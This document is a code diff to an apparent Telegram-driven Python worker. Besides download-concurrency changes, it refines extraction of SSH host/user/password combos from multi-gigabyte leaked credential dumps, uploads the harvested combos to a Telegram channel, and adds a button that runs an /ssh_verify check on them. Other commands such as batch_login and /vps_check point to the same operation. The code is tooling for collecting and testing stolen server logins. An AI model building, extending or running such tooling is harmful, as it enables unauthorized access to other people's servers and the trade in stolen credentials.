@@ -895,33 +895,6 @@ def tg_direct_dl(tg, dest, fname, t0, progress_cb=None, publish=True,
         st("download", 30, got=fs(size), total=fs(size), elapsed=ft(time.time() - t0), file=out_name, size=size)
     return str(tgt)
 
-def _tg_direct_child(tg, dest, out_name, use_items, t0, progress_path):
-    """One batch direct-TG pull in its own process.
-
-    Batch mode runs two files at once. Two Telethon asyncio loops in threads
-    of the same interpreter fight over the GIL and together pull only about
-    half of what one loop can do; separate processes give each half of the
-    tokens its own core and avoid that contention. Progress is written to a
-    small file (only about once per second) so the parent can aggregate it
-    without sharing a locked object across the spawn boundary."""
-    written = [0]
-    def cb(n):
-        written[0] += n
-        try:
-            Path(progress_path).write_text(str(written[0]))
-        except Exception:
-            pass
-    try:
-        found = tg_direct_dl(tg, dest, out_name, t0,
-                             progress_cb=cb, publish=False,
-                             workers=use_items)
-        if found:
-            return found
-    except Exception as e:
-        sys.stdout.write("batch TG child crashed for %s: %r\n" % (out_name, e))
-        sys.stdout.flush()
-    return None
-
 def download(url):
     dest = WORK / "dl"; dest.mkdir(parents=True, exist_ok=True)
     _state["err"] = None
@@ -2799,12 +2772,41 @@ def ssh_extract_text(text):
 
 
 def ssh_extract_file(path):
-    """Stream a dump and return the deduped SSH combos, one tuple per line."""
+    """Stream a dump and return the deduped SSH combos, one tuple per line.
+
+    A 4 GB combo dump is hundreds of millions of lines; handing every line to
+    Python takes minutes. grep is C and keeps only the lines that can possibly
+    be a :22 / :2222 combo, so Python parses a few thousand lines instead."""
     seen, hits = set(), []
+
+    def add(raw):
+        e = ssh_parse_line(raw)
+        if e and e[0] not in seen:
+            seen.add(e[0])
+            hits.append(e)
+
+    if shutil.which("grep"):
+        try:
+            pr = subprocess.Popen(
+                ["grep", "-aE", ":(22|2222)([^0-9]|$)", path],
+                stdout=subprocess.PIPE, stderr=subprocess.DEVNULL)
+            n = 0
+            for raw in pr.stdout:
+                n += 1
+                if n % 20000 == 0:
+                    tick("scan", 96, msg="filtering ssh combos (streamed)…",
+                         scanned=n, found=len(hits))
+                add(raw.decode("utf-8", "ignore"))
+            pr.wait()
+            return hits
+        except Exception as e:
+            sys.stdout.write("ssh grep scan failed (%r), using python scan\n" % (e,))
+            sys.stdout.flush()
+
     try:
         fh = open(path, "r", encoding="utf-8", errors="ignore")
     except Exception:
-        return []
+        return hits
     with fh:
         n = 0
         for line in fh:
@@ -2812,13 +2814,9 @@ def ssh_extract_file(path):
             if n % 2_000_000 == 0:
                 tick("scan", 96, msg="filtering ssh combos (streamed)…",
                      scanned=n, found=len(hits))
-            if ":" not in line:
+            if ":22" not in line and "2222" not in line:
                 continue
-            e = ssh_parse_line(line)
-            if not e or e[0] in seen:
-                continue
-            seen.add(e[0])
-            hits.append(e)
+            add(line)
     return hits
 
 
@@ -3262,6 +3260,59 @@ def unpack_auths(src, root, pwds=None):
         sys.stdout.write("auth unpack: %s\n" % e); sys.stdout.flush()
         return out
 
+SSH_COMBOS_MAX_SEND = 20 * 1024 * 1024
+
+
+def ship_ssh_combos(rf, task, hits, n22, n2222):
+    """Send the extracted combo file. Over 20 MB it is not uploaded as a
+    document: the runner stores it in the bin channel and sends one button
+    that runs /ssh_verify on it directly."""
+    size = os.path.getsize(str(rf))
+    if size <= SSH_COMBOS_MAX_SEND:
+        return upload(str(rf), "SSH EXTRACT — %d combos (port 22: %d · port 2222: %d)"
+                      % (len(hits), n22, n2222))
+    bin_id = 0
+    try:
+        bin_id = int(task.get("bin_channel") or 0)
+    except Exception:
+        bin_id = 0
+    up_path = str(rf)
+    if size > 40 * 1024 * 1024:
+        zp = OUT / "ssh_combos.zip"
+        with zipfile.ZipFile(zp, "w", zipfile.ZIP_DEFLATED) as z:
+            z.write(up_path, "ssh_combos.txt")
+        up_path = str(zp)
+    stored_id = None
+    if bin_id and TG:
+        try:
+            with open(up_path, "rb") as fh:
+                r = tg_post(TG_API + "sendDocument", tries=3,
+                            data={"chat_id": bin_id,
+                                  "caption": "ssh_combos.txt — verify source"},
+                            files={"document": (os.path.basename(up_path), fh)},
+                            timeout=300)
+            if r is not None and r.status_code == 200:
+                stored_id = ((r.json() or {}).get("result") or {}).get("message_id")
+        except Exception as e:
+            sys.stdout.write("ssh bin upload failed: %r\n" % (e,)); sys.stdout.flush()
+    if stored_id:
+        kb = {"inline_keyboard": [[{
+            "text": "▶ Check SSH combos (%d)" % len(hits),
+            "callback_data": "ssh_chk_bin:%d" % int(stored_id)}]]}
+        txt = ("✦ <b>SSH EXTRACT</b>\n"
+               "🔐 <code>%d</code> combos (port 22: <code>%d</code> · port 2222: <code>%d</code>)\n"
+               "📦 %s — larger than 20 MB, so it is not sent as a file.\n"
+               "Tap the button to run /ssh_verify on it now; the result is sent here automatically."
+               % (len(hits), n22, n2222, fs(size)))
+        r = tg_post(TG_API + "sendMessage", tries=3, timeout=30, json={
+            "chat_id": CHAT, "text": txt, "parse_mode": "HTML", "reply_markup": kb})
+        if r is not None and r.status_code == 200:
+            return True
+    # Fallback: upload the file (zipped when large) to the chat directly.
+    return upload(up_path, "SSH EXTRACT — %d combos (port 22: %d · port 2222: %d)"
+                  % (len(hits), n22, n2222))
+
+
 def process_vps(task):
     """/vps_promox and /vps_check on this runner — one clean VM per job."""
     global CHAT
@@ -3565,8 +3616,7 @@ def process_vps(task):
             for e in hits:
                 fh.write(e[0] + "\n")
         st("vps_pack", 99, total=len(hits))
-        sent = upload(str(rf), "SSH EXTRACT — %d combos (port 22: %d · port 2222: %d)"
-                      % (len(hits), n22, n2222))
+        sent = ship_ssh_combos(rf, task, hits, n22, n2222)
         finish(task, "done", total=len(hits),
                sent=1 if sent else 0, files=1)
         return
@@ -3622,6 +3672,365 @@ def prefer_direct(url, fallback):
     return fallback
 
 
+def batch_direct_tg(jobs, slot_count=3, progress_cb=None, on_file_done=None):
+    """Pull several batch files from Telegram at once through one shared pool.
+
+    Every streaming token opens its connections once (conns_per_token each).
+    All connections share a round-robin chunk queue over the files that are
+    currently active; when a file finishes the next pending file joins the
+    active set immediately, so every token stays busy to the end -- including
+    the last file, which used to be stuck with one slot's third of the tokens.
+
+    jobs: [{"idx", "dest", "out_name", "label", "size", "workers"}]
+    Returns {idx: {"ok": bool, "path": str|None, "written": int,
+                   "out_name": str}}.
+    """
+    import asyncio, base64
+    from collections import deque
+    from telethon import TelegramClient, errors as tg_errors
+    from telethon.sessions import StringSession
+    from telethon.tl.functions.upload import GetFileRequest
+    from telethon.tl.types import InputDocumentFileLocation
+
+    tg_sessions = json.loads(os.environ.get("TG_SESSIONS") or "{}")
+    api_id = int(os.environ.get("TG_API_ID") or 0)
+    api_hash = os.environ.get("TG_API_HASH") or ""
+    conns_per = max(1, int(os.environ.get("TG_CONNS_PER_TOKEN") or 4))
+    chunk = 1 << 20
+    if slot_count <= 0:
+        slot_count = 1
+
+    pending = []
+    for j in jobs:
+        size = int(j.get("size") or 0)
+        workers = j.get("workers") or []
+        docs = {}
+        dcs = {}
+        for w in workers:
+            tok = str(w.get("token") or "")
+            if not tok:
+                continue
+            try:
+                docs[tok] = InputDocumentFileLocation(
+                    id=int(w["doc_id"]), access_hash=int(w["access_hash"]),
+                    file_reference=base64.b64decode(w["file_reference"]),
+                    thumb_size="")
+            except Exception:
+                continue
+            try:
+                d = int(w.get("dc_id") or 1)
+            except Exception:
+                d = 1
+            dcs[d] = dcs.get(d, 0) + 1
+        if size <= 0 or not docs:
+            continue
+        pending.append({
+            "idx": j["idx"], "dest": Path(j["dest"]),
+            "out_name": j["out_name"], "label": j.get("label") or j["out_name"],
+            "size": size, "dc": max(dcs, key=dcs.get) if dcs else 1,
+            "nchunks": (size + chunk - 1) // chunk, "docs": docs,
+            "next": 0, "completed": 0, "written": 0,
+            "fd": None, "path": None, "done": False,
+        })
+
+    results = {j["idx"]: {"ok": False, "path": None, "written": 0,
+                          "out_name": j.get("out_name")} for j in jobs}
+    if not pending:
+        return results
+
+    active = deque()
+    state = {"done": 0, "abort": False, "cancel": False, "reason": "",
+             "last": time.time(), "label": None, "finished": False}
+
+    def open_job(job):
+        job["dest"].mkdir(parents=True, exist_ok=True)
+        tgt = job["dest"] / job["out_name"]
+        fd = os.open(str(tgt), os.O_RDWR | os.O_CREAT | os.O_TRUNC)
+        try:
+            os.posix_fallocate(fd, 0, job["size"])
+        except Exception:
+            try: os.ftruncate(fd, job["size"])
+            except Exception: pass
+        job["fd"] = fd
+        job["path"] = str(tgt)
+        active.append(job)
+
+    while pending and len(active) < slot_count and not state["abort"]:
+        open_job(pending.pop(0))
+
+    def take_task(token):
+        n = len(active)
+        for _ in range(n):
+            job = active[0]
+            active.rotate(-1)
+            if job["done"] or job["next"] >= job["nchunks"]:
+                continue
+            if token not in job["docs"]:
+                continue
+            ci = job["next"]
+            job["next"] += 1
+            return job, ci
+        return None, None
+
+    def finish_job(job, ok):
+        if job["done"]:
+            return
+        job["done"] = True
+        try:
+            if job["fd"] is not None:
+                os.close(job["fd"])
+        except Exception:
+            pass
+        job["fd"] = None
+        try:
+            active.remove(job)
+        except ValueError:
+            pass
+        if ok:
+            results[job["idx"]] = {"ok": True, "path": job["path"],
+                                   "written": job["written"],
+                                   "out_name": job["out_name"]}
+            if on_file_done:
+                try:
+                    on_file_done(job["idx"], job["path"], job["label"], job["written"])
+                except Exception:
+                    pass
+        else:
+            results[job["idx"]] = {"ok": False, "path": None,
+                                   "written": job["written"],
+                                   "out_name": job["out_name"]}
+            try:
+                if job["path"]:
+                    os.unlink(job["path"])
+            except Exception:
+                pass
+        if not state["abort"] and not state["cancel"] and pending:
+            open_job(pending.pop(0))
+
+    async def main_async():
+        clients = {}
+        senders = []
+        tasks = []
+        errs = {}
+
+        def note(k):
+            errs[k] = errs.get(k, 0) + 1
+
+        async def make_sender(cli, dc):
+            last = None
+            for i in range(5):
+                if state["cancel"] or state["abort"] or stop():
+                    return None
+                try:
+                    return await cli._create_exported_sender(dc)
+                except tg_errors.FloodWaitError as e:
+                    last = e
+                    await asyncio.sleep(min(e.seconds + 0.5, 12))
+                except Exception as e:
+                    last = e
+                    await asyncio.sleep(0.3 * (i + 1))
+            sys.stdout.write("batch TG sender failed: %r\n" % (last,))
+            sys.stdout.flush()
+            return None
+
+        async def connect_one(tok):
+            sess = tg_sessions.get(tok)
+            if not sess:
+                return None
+            cli = TelegramClient(StringSession(sess), api_id, api_hash,
+                                 timeout=8, retry_delay=0.5)
+            try:
+                await cli.connect()
+                await cli.get_me()
+                return tok, cli
+            except Exception as e:
+                sys.stdout.write("batch TG auth skipped (%s): %r\n" % (tok[-6:], e))
+                sys.stdout.flush()
+                try:
+                    await cli.disconnect()
+                except Exception:
+                    pass
+                return None
+
+        need = {}
+        for job in pending + list(active):
+            for tok in job["docs"]:
+                need.setdefault(tok, set()).add(job["dc"])
+
+        connected = await asyncio.gather(*[connect_one(t) for t in need],
+                                        return_exceptions=True)
+        for r in connected:
+            if isinstance(r, tuple):
+                clients[r[0]] = r[1]
+            elif isinstance(r, Exception):
+                sys.stdout.write("batch TG connect error: %r\n" % (r,))
+                sys.stdout.flush()
+        if not clients:
+            state["abort"] = True
+            state["reason"] = "no telegram session connected"
+            return
+
+        async def worker(tok, dc, cli, sender):
+            while True:
+                if state["cancel"] or state["abort"]:
+                    return
+                if not pending and not active:
+                    return
+                job, ci = take_task(tok)
+                if job is None:
+                    await asyncio.sleep(0.05)
+                    continue
+                off = ci * chunk
+                want = min(chunk, job["size"] - off)
+                ok = False
+                for attempt in range(6):
+                    if state["cancel"] or state["abort"]:
+                        return
+                    try:
+                        r = await cli._call(sender, GetFileRequest(
+                            job["docs"][tok], offset=off, limit=chunk))
+                        data = r.bytes
+                        if not data or len(data) != want:
+                            raise RuntimeError("unexpected chunk len=%d want=%d"
+                                               % (len(data), want))
+                        if job["done"]:
+                            break
+                        os.pwrite(job["fd"], data, off)
+                        job["completed"] += 1
+                        job["written"] += len(data)
+                        state["done"] += len(data)
+                        state["last"] = time.time()
+                        state["label"] = job["label"]
+                        ok = True
+                        break
+                    except tg_errors.FloodWaitError as e:
+                        note("FLOOD_WAIT")
+                        await asyncio.sleep(min(e.seconds + 0.5, 15))
+                    except asyncio.CancelledError:
+                        raise
+                    except Exception as e:
+                        note("%s: %s" % (type(e).__name__, str(e)[:90]))
+                        await asyncio.sleep(0.25 * (attempt + 1))
+                        ns = await make_sender(cli, dc)
+                        if ns is None:
+                            break
+                        sender = ns
+                if not ok:
+                    if not state["abort"] and not state["cancel"]:
+                        state["abort"] = True
+                        state["reason"] = "chunk retries failed for %s" % job["out_name"]
+                    return
+                if job["completed"] >= job["nchunks"] and not job["done"]:
+                    finish_job(job, True)
+
+        async def add_conns(tok, cli, dc):
+            for _ in range(conns_per):
+                if state["cancel"] or state["abort"]:
+                    return
+                s = await make_sender(cli, dc)
+                if s is None:
+                    return
+                senders.append((tok, dc, cli, s))
+                tasks.append(asyncio.create_task(worker(tok, dc, cli, s)))
+
+        await asyncio.gather(*[
+            add_conns(tok, cli, dc)
+            for tok, cli in clients.items()
+            for dc in sorted(need.get(tok, {1}))
+        ], return_exceptions=True)
+        sys.stdout.write("batch TG direct: %d files, %d tokens, %d connections (slots=%d)\n"
+                         % (len(pending) + len(active), len(clients), len(senders), slot_count))
+        sys.stdout.flush()
+        if not senders:
+            state["abort"] = True
+            state["reason"] = "no senders"
+            return
+
+        try:
+            await asyncio.gather(*tasks, return_exceptions=True)
+        finally:
+            for _tok, _dc, _cli, snd in senders:
+                try:
+                    await snd.disconnect()
+                except Exception:
+                    pass
+            for cli in clients.values():
+                try:
+                    await cli.disconnect()
+                except Exception:
+                    pass
+        for job in list(active):
+            finish_job(job, False)
+        sys.stdout.write("batch TG direct finished: %d bytes, abort=%s %s, errs=%d\n"
+                         % (state["done"], state["abort"], state["reason"], sum(errs.values())))
+        sys.stdout.flush()
+        for k, v in list(errs.items())[:6]:
+            sys.stdout.write("batch TG err x%d: %s\n" % (v, k))
+            sys.stdout.flush()
+
+    async def reporter():
+        reported = 0
+        try:
+            while not state["finished"]:
+                await asyncio.sleep(1.0)
+                if stop():
+                    state["cancel"] = True
+                    state["abort"] = True
+                    state["reason"] = state["reason"] or "cancelled"
+                    break
+                d = state["done"]
+                if d > reported and progress_cb is not None:
+                    try:
+                        progress_cb(d - reported, state["label"])
+                    except Exception:
+                        pass
+                    reported = d
+                if time.time() - state["last"] > 45 and (pending or active):
+                    state["abort"] = True
+                    state["reason"] = "stalled (no bytes for 45s)"
+                    break
+        finally:
+            d = state["done"]
+            if d > reported and progress_cb is not None:
+                try:
+                    progress_cb(d - reported, state["label"])
+                except Exception:
+                    pass
+
+    async def run_loop():
+        rep = asyncio.create_task(reporter())
+        try:
+            await main_async()
+        finally:
+            state["finished"] = True
+            rep.cancel()
+            try:
+                await rep
+            except BaseException:
+                pass
+
+    loop = asyncio.new_event_loop()
+    try:
+        loop.run_until_complete(run_loop())
+    except Exception as e:
+        sys.stdout.write("batch TG direct exception: %r\n" % (e,))
+        sys.stdout.flush()
+    finally:
+        try:
+            for t in asyncio.all_tasks(loop):
+                if not t.done():
+                    t.cancel()
+        except Exception:
+            pass
+        try:
+            loop.close()
+        except Exception:
+            pass
+    for job in list(active):
+        finish_job(job, False)
+    return results
+
+
 def _batch_slots():
     """How many batch files are pulled from Telegram at the same time.
 
@@ -3659,7 +4068,8 @@ def batch_download(files):
     last_file = [None]
     last_byte = [time.time()]
     stop_pub = threading.Event()
-    # The rate the card shows: measured over the last couple of seconds.
+    # The rate the card shows: smoothed over the last 8 seconds so a short
+    # burst or a lull does not flash 17 MB/s in the middle of a 200 MB/s pull.
     cur_rate = [0.0]
 
     def publisher():
@@ -3668,8 +4078,7 @@ def batch_download(files):
         It runs on its own thread: the Telegram call must never block a
         download thread, and the card has to move while the bytes flow --
         not only once a file is finished."""
-        last_got = [0.0]
-        last_at = [time.time()]
+        samples = []
         while not stop_pub.is_set():
             with lock:
                 got = done_bytes[0]
@@ -3677,15 +4086,15 @@ def batch_download(files):
                 cur = last_file[0]
                 idle = time.time() - last_byte[0]
             el = max(0.001, time.time() - t0)
-            # The rate is measured over the last few seconds, not since the
-            # start: a cumulative average starts at zero and keeps dragging
-            # the reading down long after the link is running at full speed.
+            # The rate is measured over the last 8 seconds, not cumulatively
+            # (which drags the reading down) and not over 2 seconds (which
+            # flashes 17 MB/s between two chunk bursts).
             now = time.time()
-            rate = 0.0
-            if now - last_at[0] >= 1.0:
-                rate = max(0.0, (got - last_got[0]) / (now - last_at[0]))
-                last_got[0] = got
-                last_at[0] = now
+            samples.append((now, got))
+            while len(samples) > 2 and now - samples[0][0] > 8.0:
+                samples.pop(0)
+            dt = now - samples[0][0]
+            rate = max(0.0, (got - samples[0][1]) / dt) if dt >= 0.5 else 0.0
             cur_rate[0] = rate
             note = ""
             if got == 0 and idle > 15:
@@ -3790,110 +4199,88 @@ def batch_download(files):
     pub.start()
     try:
         if direct:
-            # Every direct pull runs in its own process with its own share of
-            # the streaming tokens, so several files are fetched at the same
-            # time without two Telethon loops fighting over the GIL. The
-            # connection budget stays the same: the tokens are split.
+            # All direct files share one token pool: every streaming token opens
+            # its connections once and works through the active files' chunks.
+            # No fixed token half/third: the last file keeps full speed.
             slot_count = _batch_slots()
-            ctx = multiprocessing.get_context("spawn")
-            pending = list(direct)
-            active = {}
-
-            def submit_for_slot(slot):
-                if not pending:
-                    return
-                idx, spec = pending.pop(0)
+            jobs = []
+            skipped = []
+            for idx, spec in direct:
                 tg = spec.get("tg") or {}
                 allw = tg.get("workers") or []
-                if slot_count == 1:
-                    use_items = allw
-                elif len(allw) >= 2:
-                    use_items = allw[slot::slot_count]
-                else:
-                    use_items = allw
                 hint = spec.get("name") or tg.get("name") or ("file_%d.bin" % (idx + 1))
                 safe = re.sub(r'[\\/:*?"<>|]+', "_", hint)[:80]
                 out_name = "%02d_%s" % (idx + 1, safe)
-                prog_path = dest / (".tgprog_%d_%d" % (idx, time.time_ns()))
                 try:
-                    prog_path.unlink(missing_ok=True)
+                    size = int(tg.get("size") or spec.get("size") or 0)
+                except Exception:
+                    size = 0
+                if size <= 0 or not allw:
+                    skipped.append((idx, spec, out_name))
+                    continue
+                jobs.append({"idx": idx, "spec": spec, "size": size,
+                             "dest": str(dest), "out_name": out_name,
+                             "label": out_name, "workers": allw})
+
+            def direct_progress(n, label=None):
+                with lock:
+                    done_bytes[0] += max(0, n)
+                    if label:
+                        last_file[0] = label
+                    last_byte[0] = time.time()
+
+            def on_direct_done(idx, path, label, written):
+                with lock:
+                    paths[idx] = path
+                    done_files[0] += 1
+                    last_file[0] = label
+                    last_byte[0] = time.time()
+
+            results = {}
+            if jobs:
+                sys.stdout.write("batch TG direct start: %d files, %d slots\n"
+                                 % (len(jobs), slot_count))
+                sys.stdout.flush()
+                try:
+                    results = batch_direct_tg(jobs, slot_count,
+                                              progress_cb=direct_progress,
+                                              on_file_done=on_direct_done)
+                except Exception as e:
+                    sys.stdout.write("batch TG direct crashed: %r\n" % (e,))
+                    sys.stdout.flush()
+                    results = {}
+
+            for j in jobs:
+                idx = j["idx"]
+                r = results.get(idx) or {}
+                if r.get("ok") and r.get("path") and os.path.isfile(r["path"]):
+                    with lock:
+                        if paths[idx] is None:
+                            paths[idx] = r["path"]
+                            done_files[0] += 1
+                    continue
+                written = int(r.get("written") or 0)
+                if written:
+                    # The direct attempt counted these bytes before failing.
+                    # Roll them back before the HTTP fallback so the aggregate
+                    # counter never overstates the batch.
+                    with lock:
+                        done_bytes[0] = max(0, done_bytes[0] - written)
+                try:
+                    (dest / j["out_name"]).unlink(missing_ok=True)
                 except Exception:
                     pass
-                stop_evt = threading.Event()
+                if stop():
+                    with lock:
+                        done_files[0] += 1
+                else:
+                    sys.stdout.write("batch TG direct unavailable for %s, falling back to relay\n"
+                                     % j["out_name"])
+                    sys.stdout.flush()
+                    http_futs.append(http_ex.submit(http_file, idx, j["spec"], j["out_name"]))
 
-                def monitor(prog_path=prog_path, out_name=out_name, stop_evt=stop_evt):
-                    last = 0
-                    while not stop_evt.is_set():
-                        try:
-                            cur = int(prog_path.read_text())
-                        except Exception:
-                            cur = last
-                        if cur > last:
-                            delta = cur - last
-                            last = cur
-                            with lock:
-                                done_bytes[0] += delta
-                                last_file[0] = out_name
-                                last_byte[0] = time.time()
-                        stop_evt.wait(0.25)
-                    try:
-                        cur = int(prog_path.read_text())
-                    except Exception:
-                        cur = last
-                    if cur > last:
-                        delta = cur - last
-                        with lock:
-                            done_bytes[0] += delta
-                            last_file[0] = out_name
-                            last_byte[0] = time.time()
-
-                mt = threading.Thread(target=monitor, daemon=True)
-                mt.start()
-                fut = pex.submit(_tg_direct_child, tg, str(dest), out_name,
-                                 use_items, t0, str(prog_path))
-                active[fut] = (idx, spec, slot, prog_path, mt, stop_evt, out_name)
-
-            with ProcessPoolExecutor(max_workers=slot_count, mp_context=ctx) as pex:
-                for s in range(slot_count):
-                    submit_for_slot(s)
-                while active:
-                    done, _ = wait(list(active.keys()), return_when=FIRST_COMPLETED)
-                    for fut in done:
-                        idx, spec, slot, prog_path, mt, stop_evt, out_name = active.pop(fut)
-                        try:
-                            found = fut.result()
-                        except Exception as e:
-                            sys.stdout.write("batch TG direct failed for %s: %r\n"
-                                             % (out_name, e))
-                            sys.stdout.flush()
-                            found = None
-                        stop_evt.set()
-                        mt.join(timeout=2)
-                        if found and os.path.isfile(found) and os.path.getsize(found) > 0:
-                            paths[idx] = found
-                            mark_done(out_name)
-                        else:
-                            # The direct attempt may have reported bytes before
-                            # it failed. Roll them back before the HTTP fallback
-                            # so the aggregate counter never overstates the batch.
-                            try:
-                                rep = int(prog_path.read_text())
-                            except Exception:
-                                rep = 0
-                            with lock:
-                                done_bytes[0] = max(0, done_bytes[0] - rep)
-                            if stop():
-                                mark_done(out_name)
-                            else:
-                                sys.stdout.write("batch TG direct unavailable for %s, "
-                                                 "falling back to relay\n" % out_name)
-                                sys.stdout.flush()
-                                http_futs.append(http_ex.submit(http_file, idx, spec, out_name))
-                        try:
-                            prog_path.unlink(missing_ok=True)
-                        except Exception:
-                            pass
-                        submit_for_slot(slot)
+            for idx, spec, out_name in skipped:
+                http_futs.append(http_ex.submit(http_file, idx, spec, out_name))
 
         for f in http_futs:
             try:
@@ -4177,12 +4564,17 @@ def batch_login(task, paths, virtl=False, total_bytes=0):
 def batch_ssh_extract(task, paths, total_bytes=0):
     """Extract the port 22 / 2222 SSH combos from every file of a batch."""
     seen, hits = set(), []
-    for p in paths:
+    total_files = max(1, len(paths))
+    for fi, p in enumerate(paths):
+        st("scan", 70 + fi * 26 // total_files,
+           msg="filtering ssh combos (streamed)…", file=Path(p).name,
+           files_done=fi, files_total=len(paths), got=len(hits))
         for e in ssh_extract_file(p):
             if e[0] in seen:
                 continue
             seen.add(e[0])
             hits.append(e)
+    st("scan", 97, msg="packing ssh combos…", total=len(hits))
     if not hits:
         finish(task, "error", err="no ssh :22 / :2222 combos in the batch")
         return
@@ -4192,8 +4584,7 @@ def batch_ssh_extract(task, paths, total_bytes=0):
         for e in hits:
             fh.write(e[0] + "\n")
     st("vps_pack", 72, total=len(hits))
-    sent = upload(str(rf), "SSH EXTRACT — %d combos (port 22: %d · port 2222: %d) from %d files"
-                  % (len(hits), n22, n2222, len(paths)))
+    sent = ship_ssh_combos(rf, task, hits, n22, n2222)
     finish(task, "done", files=len(paths), bytes=total_bytes,
            mode=task.get("mode"), total=len(hits),
            sent=1 if sent else 0, working=len(hits))
